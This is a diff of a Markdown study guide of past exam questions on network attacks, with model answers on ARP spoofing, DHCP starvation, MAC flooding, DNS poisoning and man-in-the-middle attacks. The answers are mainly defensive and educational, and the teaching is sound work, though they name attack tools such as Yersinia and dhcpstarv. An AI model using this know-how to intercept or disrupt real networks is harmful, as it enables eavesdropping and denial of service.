@@ -3,29 +3,51 @@
 
 - [Social Engineering & Cyber Attacks (35)](#social-engineering--cyber-attacks-35)
   - [Network & Infrastructure Attacks (MITM, Spoofing, DoS/DDoS, MAC/DNS/DHCP attacks) (21)](#network--infrastructure-attacks-mitm-spoofing-dosddos-macdnsdhcp-attacks-21)
+    - [Previous Year Questions (21)](#previous-year-questions-21)
   - [Cyber Attack Overview & Classification (10)](#cyber-attack-overview--classification-10)
+    - [Previous Year Questions (10)](#previous-year-questions-10)
   - [Social Engineering Attacks (Phishing & Pharming) (4)](#social-engineering-attacks-phishing--pharming-4)
+    - [Previous Year Questions (4)](#previous-year-questions-4)
 - [Cryptography (31)](#cryptography-31)
+  - [Previous Year Questions (31)](#previous-year-questions-31)
 - [Firewalls & Network Defense (22)](#firewalls--network-defense-22)
+  - [Previous Year Questions (22)](#previous-year-questions-22)
 - [Malware & Security Threats (21)](#malware--security-threats-21)
+  - [Previous Year Questions (21)](#previous-year-questions-21-1)
 - [Web Security Vulnerabilities (21)](#web-security-vulnerabilities-21)
+  - [Previous Year Questions (21)](#previous-year-questions-21-2)
 - [Authentication & Access Control (17)](#authentication--access-control-17)
   - [Two-Factor / Multi-Factor Authentication (8)](#two-factor--multi-factor-authentication-8)
+    - [Previous Year Questions (8)](#previous-year-questions-8)
   - [Digital Signatures & Certificates (7)](#digital-signatures--certificates-7)
+    - [Previous Year Questions (7)](#previous-year-questions-7)
   - [Other (LDAP, Password Protection) (2)](#other-ldap-password-protection-2)
+    - [Previous Year Questions (2)](#previous-year-questions-2)
 - [Cryptography & Network Security (14)](#cryptography--network-security-14)
   - [GK / English Essay Questions (Off-topic) (6)](#gk--english-essay-questions-off-topic-6)
+    - [Previous Year Questions (6)](#previous-year-questions-6)
   - [Cryptography & Network Security Core (5)](#cryptography--network-security-core-5)
+    - [Previous Year Questions (5)](#previous-year-questions-5)
   - [Operating System Questions (Misplaced) (2)](#operating-system-questions-misplaced-2)
+    - [Previous Year Questions (2)](#previous-year-questions-2-1)
   - [Software Release Security Practices (1)](#software-release-security-practices-1)
+    - [Previous Year Questions (1)](#previous-year-questions-1)
 - [Security Protocols (SSL/TLS, HTTPS) (12)](#security-protocols-ssltls-https-12)
+  - [Previous Year Questions (12)](#previous-year-questions-12)
 - [Cyber Crime & Security (10)](#cyber-crime--security-10)
+  - [Previous Year Questions (10)](#previous-year-questions-10-1)
 - [Security Principles (CIA Triad) (9)](#security-principles-cia-triad-9)
+  - [Previous Year Questions (9)](#previous-year-questions-9)
 - [VPN & Tunneling Protocols (IPsec, SSL VPN) (7)](#vpn--tunneling-protocols-ipsec-ssl-vpn-7)
+  - [Previous Year Questions (7)](#previous-year-questions-7-1)
 - [Critical Information Infrastructure (CII) & Cyber Governance (3)](#critical-information-infrastructure-cii--cyber-governance-3)
+  - [Previous Year Questions (3)](#previous-year-questions-3)
 - [Cryptography & Network Security Scenarios (3)](#cryptography--network-security-scenarios-3)
+  - [Previous Year Questions (3)](#previous-year-questions-3-1)
 - [Email & Messaging Security (Spam, Phishing) (3)](#email--messaging-security-spam-phishing-3)
+  - [Previous Year Questions (3)](#previous-year-questions-3-2)
 - [Buffer Overflow & Software Vulnerabilities (1)](#buffer-overflow--software-vulnerabilities-1)
+  - [Previous Year Questions (1)](#previous-year-questions-1-1)
 
 <!-- TOC END -->
 
@@ -33,10 +55,50 @@
 
 ## Social Engineering & Cyber Attacks (35)
 
-
 ### Network & Infrastructure Attacks (MITM, Spoofing, DoS/DDoS, MAC/DNS/DHCP attacks) (21)
 
-1. **(b) What is an ARP poisoning attack, and how does it work?** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
+#### Previous Year Questions (21)
+
+1. **Man-in-the-Middle (MitM) Attack: How does a MitM attack occur in banking transactions, and what specific steps should be taken to prevent and mitigate it?** *[Combined Bank Assistant Network Engineer 16-10-2026]*
+
+    Answer: A Man-in-the-Middle (MitM) attack occurs when an attacker secretly intercepts, alters, or relays communication between a banking client and the bank server without either party knowing.
+
+    - How MitM Occurs in Banking Transactions:
+      - ARP Spoofing: On a local LAN, the attacker sends forged ARP replies linking their MAC address to the default gateway's IP, intercepting all unencrypted local banking traffic.
+      - DNS Spoofing / Cache Poisoning: Corrupts DNS records to redirect users typing the bank's URL to a fake phishing server.
+      - SSL/TLS Stripping: Downgrades HTTPS connections to unencrypted HTTP, allowing the attacker to read login credentials and transaction OTPs in plain text.
+      - Rogue Wi-Fi Hotspots (Evil Twin): An attacker sets up a fake public Wi-Fi access point in public venues to capture mobile banking sessions.
+      - Session Hijacking: Stealing active session cookies or authentication tokens to authorize unauthorized transactions.
+    - Prevention and Mitigation Steps:
+      - Enforce End-to-End TLS 1.3: Mandate strong encryption for all web and mobile banking endpoints, disabling outdated SSL/TLS ciphers.
+      - HTTP Strict Transport Security (HSTS): Configure `HSTS` headers with preloading to prevent SSL stripping attacks.
+      - Certificate Pinning: Implement SSL certificate / public key pinning in mobile banking apps to block rogue CA certificates and proxies.
+      - Dynamic ARP Inspection (DAI) and DHCP Snooping: Enable DAI on enterprise switches to block fake ARP packets.
+      - Mutual TLS (mTLS): Require client certificate authentication for critical API transactions between branch systems and core banking servers.
+      - Out-of-Band Multi-Factor Authentication: Send one-time passwords (OTP) or transaction signing prompts via separate, encrypted channels.
+
+   The bank-transaction case
+   ![An attacker intercepting the traffic between a client and a server in a man-in-the-middle attack](images/mitm-attack-gfg.jpg)
+
+   *In banking the attacker's goal is either to **read** the session cookie and replay it, or to **change** the account number and amount while the transfer is in flight. The countermeasures that actually work are end-to-end TLS with certificate pinning, **transaction signing** or an OTP that names the payee and amount, and out-of-band confirmation by SMS — so changing the payment in transit invalidates the confirmation. (Diagram: GeeksforGeeks, "Man in the Middle Attack".)*
+
+2. **How does Dynamic ARP Inspection (DAI) help prevent ARP spoofing with the aid of the DHCP snooping binding database?** *[Combined Bank Assistant Network Engineer 16-10-2026]*
+
+    Answer: Dynamic ARP Inspection (DAI) prevents ARP spoofing on a local switch by intercepting all ARP packets on untrusted switch ports and verifying their IP-to-MAC bindings against the trusted DHCP snooping binding database.
+
+    - The ARP Spoofing Problem:
+      Because standard ARP is stateless and lacks authentication, any host can broadcast unsolicited ARP replies claiming ownership of another device's IP (e.g. the default gateway), poisoning neighbor ARP caches.
+    - How DHCP Snooping Builds the Database:
+      When DHCP snooping is enabled, the switch tracks DHCP negotiations on untrusted ports and records valid leases (IP address, MAC address, lease time, VLAN, and switch port) into a secure DHCP Snooping Binding Table.
+    - How DAI Validates ARP Packets:
+      - Switch ports are categorized as Trusted (connected to routers, switches, servers) or Untrusted (connected to end-user hosts).
+      - All ARP requests and replies arriving on untrusted ports are intercepted by the switch CPU/hardware.
+      - DAI compares the sender's MAC and IP address in the ARP packet against the DHCP snooping binding database (or static ARP access-lists for static IPs).
+      - If a valid match exists, the ARP packet is forwarded normally.
+      - If the binding does not match (or is missing), DAI immediately drops the packet and logs an alert.
+    - Rate Limiting: DAI also enforces rate-limiting on ARP packets to prevent CPU denial-of-service exhaustion on the switch.
+
+3. **(b) What is an ARP poisoning attack, and how does it work?** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
 
 Answer: ARP poisoning (also called ARP spoofing) is a LAN attack in which the attacker sends forged ARP reply messages to associate their own MAC address with the IP address of another device — usually the default gateway — so that traffic meant for that device is delivered to the attacker instead.
 
@@ -80,7 +142,7 @@ Answer: ARP poisoning (also called ARP spoofing) is a LAN attack in which the at
    - Network segmentation with VLANs, so the attack surface is smaller.
    - Encryption (HTTPS, SSH, VPN) — even if traffic is intercepted, it cannot be read.
 
-2. **What is a Man-in-the-Middle (MITM) attack? Describe two countermeasures to prevent it.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
+4. **What is a Man-in-the-Middle (MITM) attack? Describe two countermeasures to prevent it.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
 
 Answer: A Man-in-the-Middle attack is one in which the attacker secretly positions themselves between two communicating parties, relaying and possibly altering the messages, while both parties believe they are talking directly to each other.
 
@@ -108,7 +170,7 @@ Answer: A Man-in-the-Middle attack is one in which the attacker secretly positio
 
    - Additional controls: multi-factor authentication (a stolen password is not enough), DNSSEC against DNS spoofing, and user training to never click through certificate warnings.
 
-3. **What is a DoS attack? Explain the mechanism of a DDoS attack and how it differs from a simple DoS attack.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
+5. **What is a DoS attack? Explain the mechanism of a DDoS attack and how it differs from a simple DoS attack.** *[NPCBL Sub Assistant Engineer: Cyber Security Analyst Date: 11 July 2026 (ET: N/A)]*
 
 Answer: A DoS (Denial of Service) attack aims to make a service unavailable to its legitimate users by exhausting its resources — bandwidth, CPU, memory or connection table.
 
@@ -140,7 +202,7 @@ Answer: A DoS (Denial of Service) attack aims to make a service unavailable to i
    Mitigation
    - Rate limiting and traffic filtering, a DDoS protection service or scrubbing centre (Cloudflare, Akamai), CDN to absorb volume, anycast distribution, adequate over-provisioned bandwidth, SYN cookies against SYN floods, and an incident response plan agreed with the ISP in advance.
 
-4. **What is a Man-inThe Middle (MitM) attack? How can it be prevented?** *[BPSC (Ministry of Food) Network/Website Manager (CSE) 21.05.2025 compact it 1337 (ET: N/A)]*
+6. **What is a Man-inThe Middle (MitM) attack? How can it be prevented?** *[BPSC (Ministry of Food) Network/Website Manager (CSE) 21.05.2025 compact it 1337 (ET: N/A)]*
 
 Answer: A Man-in-the-Middle attack is one where the attacker inserts themselves between two parties, intercepting and possibly altering their communication while both believe they are talking directly to each other.
 
@@ -171,7 +233,7 @@ Answer: A Man-in-the-Middle attack is one where the attacker inserts themselves 
    - Short session timeouts and secure, HttpOnly cookies.
    - User awareness — check the domain name, avoid public Wi-Fi for banking, and never ignore browser security warnings.
 
-5. **How to attack DHCP server in MIMA?** *[Titas Gas Assistant Engineer (CSE) 24.05.2024 compact it 416 (ET: BUET)]*
+7. **How to attack DHCP server in MIMA?** *[Titas Gas Assistant Engineer (CSE) 24.05.2024 compact it 416 (ET: BUET)]*
 
 Answer: The question asks how DHCP is abused to set up a Man-in-the-Middle Attack. The technique has two stages: DHCP starvation, then a rogue DHCP server.
 
@@ -211,7 +273,7 @@ Answer: The question asks how DHCP is abused to set up a Man-in-the-Middle Attac
    - Dynamic ARP Inspection, which builds on the DHCP snooping binding table.
    - 802.1X port authentication so unauthorised devices cannot join the LAN at all.
 
-6. **Describe a man-in the middle attack on the Diffie-Hellman key exchange protocol in which the adversary generates two public key pairs for the attack.** *[Bangladesh Bank Assistant Programmer 03.02.2023 compact it 434 (ET: BIBM)]*
+8. **Describe a man-in the middle attack on the Diffie-Hellman key exchange protocol in which the adversary generates two public key pairs for the attack.** *[Bangladesh Bank Assistant Programmer 03.02.2023 compact it 434 (ET: BIBM)]*
 
 Answer: Diffie-Hellman lets two parties agree a shared secret over an insecure channel, but in its basic form it provides NO AUTHENTICATION. That is exactly the weakness the attack exploits.
 
@@ -266,7 +328,7 @@ Answer: Diffie-Hellman lets two parties agree a shared secret over an insecure c
     - Certificates from a trusted CA to bind a public key to an identity.
     - Pre-shared keys or a password-authenticated key exchange for closed systems.
 
-7. **What is MAC flooding? How to prevent MAC flooding?** *[Teletalk Assistant Manager (IT) 2023 compact it 466 (ET: N/A)], [Telephone Shilpa Sangstha Ltd. (TSS) Assistant Programmer 2022 compact it 717 (ET: N/A)]*
+9. **What is MAC flooding? How to prevent MAC flooding?** *[Teletalk Assistant Manager (IT) 2023 compact it 466 (ET: N/A)], [Telephone Shilpa Sangstha Ltd. (TSS) Assistant Programmer 2022 compact it 717 (ET: N/A)]*
 
 Answer: MAC flooding is a Layer 2 attack in which the attacker floods a switch with frames carrying thousands of fake source MAC addresses, overflowing the switch's CAM table (MAC address table).
 
@@ -313,7 +375,77 @@ Answer: MAC flooding is a Layer 2 attack in which the attacker floods a switch w
     - Monitoring — alert on abnormal CAM table growth.
     - Encryption so that even sniffed traffic is unreadable.
 
-8. **What is Denial of Service (DoS) is and NAT?** *[NSDA Assistant Maintenance Engineer Date: 04-03-2022 compact it 659 (ET: N/A)]*
+10. **What is DHCP starvation and how DHCP starvation work with diagram? Write down the related attack introduced by DHCP starvation?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
+
+Answer: DHCP starvation is a denial-of-service attack in which the attacker exhausts the DHCP server's pool of IP addresses by flooding it with requests carrying spoofed MAC addresses, so legitimate clients can no longer obtain an address.
+
+    How it works
+    ```
+    STEP 1   Attacker floods DHCPDISCOVER messages, each with a different
+             random spoofed MAC address
+                 Attacker  ---->  DHCP Server
+
+    STEP 2   The server allocates a lease to every request, believing each one
+             is a different new device
+                 DHCP Server: lease 1, lease 2, lease 3 ... lease N
+
+    STEP 3   The address pool is EXHAUSTED
+                 A genuine new client asks for an address and gets nothing
+                 -> Denial of Service
+
+    STEP 4   The attacker now starts a ROGUE DHCP server and answers instead,
+             handing out itself as the gateway and the DNS server
+                 -> every new client's traffic flows through the attacker
+                 -> this is the related attack: ROGUE DHCP / MAN-IN-THE-MIDDLE
+
+    DEFENCE   DHCP snooping on the switch (trust only the port where the real
+              server lives), port security, and rate-limiting DHCP messages.
+    ```
+
+    - Step 1 — the attacker runs a tool (Yersinia, dhcpstarv) that sends thousands of DHCPDISCOVER messages, each with a different randomly generated source MAC address.
+    - Step 2 — the DHCP server treats each as a new client and reserves an address for it.
+    - Step 3 — within seconds the entire scope is leased out to non-existent clients.
+    - Step 4 — a real client requesting an address gets no offer, so it cannot join the network.
+
+    Related attack introduced by DHCP starvation — the Rogue DHCP Server attack
+    - Starvation alone is only a denial of service. Its real purpose is to clear the way for a rogue server.
+    - Once the legitimate server is exhausted, the attacker starts their own DHCP server on the LAN.
+    - It answers clients with a valid IP but sets the default gateway and DNS server to the attacker's machine.
+    - Every packet the client sends now passes through the attacker — a full Man-in-the-Middle attack, enabling sniffing, traffic modification and DNS-based redirection to fake sites.
+
+    Prevention
+    - DHCP snooping — mark only the port facing the real DHCP server as trusted; DHCP OFFER and ACK messages arriving on untrusted ports are dropped, blocking the rogue server.
+    - Rate limiting DHCP messages on untrusted ports (`ip dhcp snooping limit rate 15`), which stops the starvation flood itself.
+    - Port security limiting MAC addresses per port, so thousands of spoofed MACs cannot come from one port.
+    - 802.1X authentication so unauthorised devices never reach the LAN.
+    - Dynamic ARP Inspection built on the DHCP snooping binding table.
+
+11. **What is MAC flooding attack? What is the impact of this switch?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
+
+Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) table by sending a rapid stream of frames with thousands of forged source MAC addresses.
+
+    How the attack works
+    - A switch normally learns which MAC address sits on which port and stores that mapping in a fixed-size CAM table.
+    - The attacker sends frames with randomly generated source MACs, filling the table completely.
+    - Legitimate entries are evicted to make room.
+
+    Impact on the switch
+    - Fails open into hub mode — when the switch receives a frame for a destination no longer in its CAM table, it must flood the frame out of every port. The switch effectively stops switching and starts broadcasting.
+    - Loss of confidentiality — the attacker now receives copies of traffic intended for other hosts and can sniff passwords, emails and session cookies.
+    - Performance degradation — every frame is broadcast, wasting bandwidth on all ports and increasing CPU load on every connected host.
+    - CPU and memory exhaustion on the switch itself.
+    - Gateway to further attacks — sniffed traffic enables session hijacking and Man-in-the-Middle attacks; it is often combined with ARP spoofing.
+    - Possible network instability or crash in extreme cases.
+
+    Prevention
+    - Port security with a maximum MAC count per port and a violation action of `shutdown` or `restrict`.
+    - Sticky MAC learning so the first learned address is bound to the port.
+    - 802.1X port-based authentication.
+    - VLAN segmentation to limit exposure, and disabling unused ports.
+    - Traffic monitoring to alert on abnormal CAM table growth.
+    - Encryption so sniffed traffic remains unreadable even if the attack succeeds.
+
+12. **What is Denial of Service (DoS) is and NAT?** *[NSDA Assistant Maintenance Engineer Date: 04-03-2022 compact it 659 (ET: N/A)]*
 
 Answer:
 
@@ -332,7 +464,7 @@ Answer:
 
     - The two are unrelated topics: DoS is an attack, NAT is an addressing technique — though NAT does incidentally shield internal hosts from being targeted directly.
 
-9. **What do you understand by DOS attack and Man-in-the-middle attack? Please explain how it can be occurred?** *[BPSC (Ministry of Home Affairs) Assistant Database Administrator (CSE) 2022 compact it 667 (ET: N/A)]*
+13. **What do you understand by DOS attack and Man-in-the-middle attack? Please explain how it can be occurred?** *[BPSC (Ministry of Home Affairs) Assistant Database Administrator (CSE) 2022 compact it 667 (ET: N/A)]*
 
 Answer:
 
@@ -359,7 +491,7 @@ Answer:
     - Against DoS: rate limiting, filtering, DDoS protection services, SYN cookies, adequate bandwidth.
     - Against MITM: HTTPS with certificate validation, HSTS, VPN, Dynamic ARP Inspection, DHCP snooping, DNSSEC, and multi-factor authentication.
 
-10. **What do you mean by a DNS poisoning attack, and how does it work?** *[GTCL Assistant Engineer (CSE) 2022 compact it 685 (ET: BUET)]*
+14. **What do you mean by a DNS poisoning attack, and how does it work?** *[GTCL Assistant Engineer (CSE) 2022 compact it 685 (ET: BUET)]*
 
 Answer: DNS poisoning (also called DNS cache poisoning or DNS spoofing) is an attack in which false address records are inserted into a DNS resolver's cache, so that users who type a legitimate domain name are silently sent to the attacker's server.
 
@@ -405,77 +537,7 @@ Answer: DNS poisoning (also called DNS cache poisoning or DNS spoofing) is an at
     - Keep resolver software patched, restrict recursion to internal clients, and use trusted resolvers.
     - HTTPS with certificate validation — even if the DNS is poisoned, the attacker cannot present a valid certificate for the real domain.
 
-11. **What is DHCP starvation and how DHCP starvation work with diagram? Write down the related attack introduced by DHCP starvation?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
-
-Answer: DHCP starvation is a denial-of-service attack in which the attacker exhausts the DHCP server's pool of IP addresses by flooding it with requests carrying spoofed MAC addresses, so legitimate clients can no longer obtain an address.
-
-    How it works
-    ```
-    STEP 1   Attacker floods DHCPDISCOVER messages, each with a different
-             random spoofed MAC address
-                 Attacker  ---->  DHCP Server
-
-    STEP 2   The server allocates a lease to every request, believing each one
-             is a different new device
-                 DHCP Server: lease 1, lease 2, lease 3 ... lease N
-
-    STEP 3   The address pool is EXHAUSTED
-                 A genuine new client asks for an address and gets nothing
-                 -> Denial of Service
-
-    STEP 4   The attacker now starts a ROGUE DHCP server and answers instead,
-             handing out itself as the gateway and the DNS server
-                 -> every new client's traffic flows through the attacker
-                 -> this is the related attack: ROGUE DHCP / MAN-IN-THE-MIDDLE
-
-    DEFENCE   DHCP snooping on the switch (trust only the port where the real
-              server lives), port security, and rate-limiting DHCP messages.
-    ```
-
-    - Step 1 — the attacker runs a tool (Yersinia, dhcpstarv) that sends thousands of DHCPDISCOVER messages, each with a different randomly generated source MAC address.
-    - Step 2 — the DHCP server treats each as a new client and reserves an address for it.
-    - Step 3 — within seconds the entire scope is leased out to non-existent clients.
-    - Step 4 — a real client requesting an address gets no offer, so it cannot join the network.
-
-    Related attack introduced by DHCP starvation — the Rogue DHCP Server attack
-    - Starvation alone is only a denial of service. Its real purpose is to clear the way for a rogue server.
-    - Once the legitimate server is exhausted, the attacker starts their own DHCP server on the LAN.
-    - It answers clients with a valid IP but sets the default gateway and DNS server to the attacker's machine.
-    - Every packet the client sends now passes through the attacker — a full Man-in-the-Middle attack, enabling sniffing, traffic modification and DNS-based redirection to fake sites.
-
-    Prevention
-    - DHCP snooping — mark only the port facing the real DHCP server as trusted; DHCP OFFER and ACK messages arriving on untrusted ports are dropped, blocking the rogue server.
-    - Rate limiting DHCP messages on untrusted ports (`ip dhcp snooping limit rate 15`), which stops the starvation flood itself.
-    - Port security limiting MAC addresses per port, so thousands of spoofed MACs cannot come from one port.
-    - 802.1X authentication so unauthorised devices never reach the LAN.
-    - Dynamic ARP Inspection built on the DHCP snooping binding table.
-
-12. **What is MAC flooding attack? What is the impact of this switch?** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
-
-Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) table by sending a rapid stream of frames with thousands of forged source MAC addresses.
-
-    How the attack works
-    - A switch normally learns which MAC address sits on which port and stores that mapping in a fixed-size CAM table.
-    - The attacker sends frames with randomly generated source MACs, filling the table completely.
-    - Legitimate entries are evicted to make room.
-
-    Impact on the switch
-    - Fails open into hub mode — when the switch receives a frame for a destination no longer in its CAM table, it must flood the frame out of every port. The switch effectively stops switching and starts broadcasting.
-    - Loss of confidentiality — the attacker now receives copies of traffic intended for other hosts and can sniff passwords, emails and session cookies.
-    - Performance degradation — every frame is broadcast, wasting bandwidth on all ports and increasing CPU load on every connected host.
-    - CPU and memory exhaustion on the switch itself.
-    - Gateway to further attacks — sniffed traffic enables session hijacking and Man-in-the-Middle attacks; it is often combined with ARP spoofing.
-    - Possible network instability or crash in extreme cases.
-
-    Prevention
-    - Port security with a maximum MAC count per port and a violation action of `shutdown` or `restrict`.
-    - Sticky MAC learning so the first learned address is bound to the port.
-    - 802.1X port-based authentication.
-    - VLAN segmentation to limit exposure, and disabling unused ports.
-    - Traffic monitoring to alert on abnormal CAM table growth.
-    - Encryption so sniffed traffic remains unreadable even if the attack succeeds.
-
-13. **What is DDoS and SQL Injection attack?** *[Sonali Bank Ltd. Officer IT 2021 compact it 909 (ET: N/A)]*
+15. **What is DDoS and SQL Injection attack?** *[Sonali Bank Ltd. Officer IT 2021 compact it 909 (ET: N/A)]*
 
 Answer:
 
@@ -520,7 +582,7 @@ Answer:
 
    *The fix for SQL injection is always the same — **parameterised queries (prepared statements)**, plus input validation and least-privilege database accounts. (Diagram: GeeksforGeeks, "SQL Injection".)*
 
-14. **Explain ARP Spoofing attack with diagram. Why ARP spoofing attacker used to launch Man-in-the-Middle attack.** *[SGFL Assistant General Engineer 2021 compact it 936 (ET: BUET)]*
+16. **Explain ARP Spoofing attack with diagram. Why ARP spoofing attacker used to launch Man-in-the-Middle attack.** *[SGFL Assistant General Engineer 2021 compact it 936 (ET: BUET)]*
 
 Answer: ARP spoofing is an attack in which forged ARP reply messages are sent on a LAN to bind the attacker's MAC address to another host's IP address, so traffic for that host is delivered to the attacker.
 
@@ -567,7 +629,7 @@ Answer: ARP spoofing is an attack in which forged ARP reply messages are sent on
 
    *ARP spoofing is the standard way to get **into the middle**. Once both the victim and the gateway have poisoned caches, the attacker sits on the path in both directions and can read, change or drop anything that is not encrypted — which is exactly the position a man-in-the-middle attack needs. (Diagram: GeeksforGeeks, "ARP Spoofing".)*
 
-15. **Difference between spoofing and sniffing** *[Combined 4 Banks Assistant Programmer 2020 compact it 1002 (ET: DU)]*
+17. **Difference between spoofing and sniffing** *[Combined 4 Banks Assistant Programmer 2020 compact it 1002 (ET: DU)]*
 
 Answer:
 
@@ -588,7 +650,7 @@ Answer:
     - So the attacker first SPOOFS (ARP spoofing or MAC flooding) to redirect traffic to themselves, and then SNIFFS the redirected traffic.
     - Spoofing is the means; sniffing is the objective.
 
-16. **(d) Explain the principle of man in the middle and session hijacking attack with appropriate diagrams.** *[BPSC Assistant Programmer (CSE) 2019 compact it 1134-1136 (ET: N/A)]*
+18. **(d) Explain the principle of man in the middle and session hijacking attack with appropriate diagrams.** *[BPSC Assistant Programmer (CSE) 2019 compact it 1134-1136 (ET: N/A)]*
 
 Answer:
 
@@ -645,7 +707,7 @@ Answer:
     Difference between the two
     - MITM intercepts the CHANNEL and can read everything from the start. Session hijacking steals the CREDENTIAL TOKEN and impersonates the user afterwards, often without ever seeing the traffic again.
 
-17. **(b) What is DHCP Starvation Attack? Explain briefly.** *[BPSC Assistant Programmer (CSE) 2019 compact it 1138 (ET: N/A)]*
+19. **(b) What is DHCP Starvation Attack? Explain briefly.** *[BPSC Assistant Programmer (CSE) 2019 compact it 1138 (ET: N/A)]*
 
 Answer: DHCP starvation is a denial-of-service attack in which the attacker exhausts the DHCP server's entire pool of IP addresses, so no legitimate client can obtain one.
 
@@ -665,7 +727,7 @@ Answer: DHCP starvation is a denial-of-service attack in which the attacker exha
     - Port security limiting MAC addresses per port.
     - 802.1X authentication so unauthorised devices cannot connect.
 
-18. **Briefly describe about DoS, IP address spoofing and Man-in-the-middle attacks.** *[BPDB Assistant Engineer (CSE) 2018 compact it 1215 (ET: N/A)]*
+20. **Briefly describe about DoS, IP address spoofing and Man-in-the-middle attacks.** *[BPDB Assistant Engineer (CSE) 2018 compact it 1215 (ET: N/A)]*
 
 Answer:
 
@@ -694,7 +756,7 @@ Answer:
 
    ***DoS** — flood a service until legitimate users cannot reach it. **IP spoofing** — forge the source address of packets so the traffic looks as if it came from a trusted host, hiding the attacker and defeating address-based filters. **MitM** — intercept and possibly alter traffic between two parties who believe they are talking directly. (Diagram: GeeksforGeeks, "Man in the Middle Attack".)*
 
-19. **What is MAC Flood in Switch? How attacker gets benefitted from it?** *[BTCL Assistant Manager (Technical) 2017 compact it 1255 (ET: N/A)]*
+21. **What is MAC Flood in Switch? How attacker gets benefitted from it?** *[BTCL Assistant Manager (Technical) 2017 compact it 1255 (ET: N/A)]*
 
 Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) table by sending thousands of frames with forged source MAC addresses, forcing the switch to abandon selective forwarding.
 
@@ -716,46 +778,6 @@ Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) ta
     - Port security — limit MAC addresses per port with a violation action of shutdown or restrict. This is the direct fix.
     - Sticky MAC binding, 802.1X authentication, VLAN segmentation, disabling unused ports, monitoring CAM table size, and encryption so that captured traffic is unreadable.
 
-
-20. **Man-in-the-Middle (MitM) Attack: How does a MitM attack occur in banking transactions, and what specific steps should be taken to prevent and mitigate it?** *[Combined Bank Assistant Network Engineer 16-10-2026]*
-
-    Answer: A Man-in-the-Middle (MitM) attack occurs when an attacker secretly intercepts, alters, or relays communication between a banking client and the bank server without either party knowing.
-
-    - How MitM Occurs in Banking Transactions:
-      - ARP Spoofing: On a local LAN, the attacker sends forged ARP replies linking their MAC address to the default gateway's IP, intercepting all unencrypted local banking traffic.
-      - DNS Spoofing / Cache Poisoning: Corrupts DNS records to redirect users typing the bank's URL to a fake phishing server.
-      - SSL/TLS Stripping: Downgrades HTTPS connections to unencrypted HTTP, allowing the attacker to read login credentials and transaction OTPs in plain text.
-      - Rogue Wi-Fi Hotspots (Evil Twin): An attacker sets up a fake public Wi-Fi access point in public venues to capture mobile banking sessions.
-      - Session Hijacking: Stealing active session cookies or authentication tokens to authorize unauthorized transactions.
-    - Prevention and Mitigation Steps:
-      - Enforce End-to-End TLS 1.3: Mandate strong encryption for all web and mobile banking endpoints, disabling outdated SSL/TLS ciphers.
-      - HTTP Strict Transport Security (HSTS): Configure `HSTS` headers with preloading to prevent SSL stripping attacks.
-      - Certificate Pinning: Implement SSL certificate / public key pinning in mobile banking apps to block rogue CA certificates and proxies.
-      - Dynamic ARP Inspection (DAI) and DHCP Snooping: Enable DAI on enterprise switches to block fake ARP packets.
-      - Mutual TLS (mTLS): Require client certificate authentication for critical API transactions between branch systems and core banking servers.
-      - Out-of-Band Multi-Factor Authentication: Send one-time passwords (OTP) or transaction signing prompts via separate, encrypted channels.
-
-   The bank-transaction case
-   ![An attacker intercepting the traffic between a client and a server in a man-in-the-middle attack](images/mitm-attack-gfg.jpg)
-
-   *In banking the attacker's goal is either to **read** the session cookie and replay it, or to **change** the account number and amount while the transfer is in flight. The countermeasures that actually work are end-to-end TLS with certificate pinning, **transaction signing** or an OTP that names the payee and amount, and out-of-band confirmation by SMS — so changing the payment in transit invalidates the confirmation. (Diagram: GeeksforGeeks, "Man in the Middle Attack".)*
-
-21. **How does Dynamic ARP Inspection (DAI) help prevent ARP spoofing with the aid of the DHCP snooping binding database?** *[Combined Bank Assistant Network Engineer 16-10-2026]*
-
-    Answer: Dynamic ARP Inspection (DAI) prevents ARP spoofing on a local switch by intercepting all ARP packets on untrusted switch ports and verifying their IP-to-MAC bindings against the trusted DHCP snooping binding database.
-
-    - The ARP Spoofing Problem:
-      Because standard ARP is stateless and lacks authentication, any host can broadcast unsolicited ARP replies claiming ownership of another device's IP (e.g. the default gateway), poisoning neighbor ARP caches.
-    - How DHCP Snooping Builds the Database:
-      When DHCP snooping is enabled, the switch tracks DHCP negotiations on untrusted ports and records valid leases (IP address, MAC address, lease time, VLAN, and switch port) into a secure DHCP Snooping Binding Table.
-    - How DAI Validates ARP Packets:
-      - Switch ports are categorized as Trusted (connected to routers, switches, servers) or Untrusted (connected to end-user hosts).
-      - All ARP requests and replies arriving on untrusted ports are intercepted by the switch CPU/hardware.
-      - DAI compares the sender's MAC and IP address in the ARP packet against the DHCP snooping binding database (or static ARP access-lists for static IPs).
-      - If a valid match exists, the ARP packet is forwarded normally.
-      - If the binding does not match (or is missing), DAI immediately drops the packet and logs an alert.
-    - Rate Limiting: DAI also enforces rate-limiting on ARP packets to prevent CPU denial-of-service exhaustion on the switch.
-
 ### Cyber Attack Overview & Classification (10)
 
    What DAI inspects
@@ -763,7 +785,37 @@ Answer: MAC flooding is an attack that overflows a switch's CAM (MAC address) ta
 
    ***DHCP snooping** builds a trusted table of which IP address was legitimately handed to which MAC on which switch port. **Dynamic ARP Inspection** then checks every ARP packet arriving on an untrusted port against that table and drops any whose IP–MAC pair does not match. The forged reply never reaches the victim, so the cache is never poisoned. (Diagram: GeeksforGeeks, "ARP Spoofing".)*
 
-1. **Let you procure a microfinance application and host it in your office's data centre. What kind of cyber-security threats should you be aware of and what steps would you take to mitigate the threats?** *[Combined Bank Senior Officer (IT) 17.05.2024 compact it 332 (ET: BIBM)]*
+#### Previous Year Questions (10)
+
